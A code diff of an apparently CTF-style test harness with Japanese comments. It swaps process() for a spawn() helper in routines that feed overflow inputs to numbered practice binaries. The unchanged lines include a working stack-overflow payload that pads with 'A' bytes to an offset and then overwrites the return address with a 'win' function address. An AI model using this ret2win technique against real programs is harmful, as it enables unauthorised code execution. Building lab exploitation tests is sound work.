@@ -34,7 +34,7 @@ def _run_simple(level: int) -> bool:
         # 番外: 溢れないことの確認。300 バイト流しても読み取りは 255 で切り詰められる。
         ok = True
         for size in (300, 4096):
-            io = process(f"./{binary}", aslr=use_aslr)
+            io = spawn(binary, no_aslr=not use_aslr)
             io.sendline(b"A" * size)
             io.shutdown("send")
             out = io.recvall(timeout=5).decode(errors="replace")
@@ -49,7 +49,7 @@ def _run_simple(level: int) -> bool:
 
     if level == 9:
         # 番外: カナリアが付かないことの確認。落ちなければ期待どおり。
-        io = process(f"./{binary}", aslr=use_aslr)
+        io = spawn(binary, no_aslr=not use_aslr)
         io.sendline(b"A" * 300)
         io.shutdown("send")
         out = io.recvall(timeout=3)
@@ -65,7 +65,7 @@ def _run_simple(level: int) -> bool:
         if not clean(raw):
             log.failure("win のアドレスに空白バイトが入っている")
             return False
-        io = process(f"./{binary}", aslr=use_aslr)
+        io = spawn(binary, no_aslr=not use_aslr)
         io.sendline(b"A" * OFFSET + raw)
         io.shutdown("send")
         out = io.recvall(timeout=5).decode(errors="replace")
@@ -80,7 +80,7 @@ def _run_simple(level: int) -> bool:
     raw = p64(win)
     log.info(f"gadget_exec_cmd = {win:#x} (marker={mark})")
 
-    io = process(f"./{binary}", aslr=use_aslr)
+    io = spawn(binary, no_aslr=not use_aslr)
     io.sendline(b"A" * OFFSET + raw)
     io.shutdown("send")
     out = io.recvall(timeout=5).decode(errors="replace")
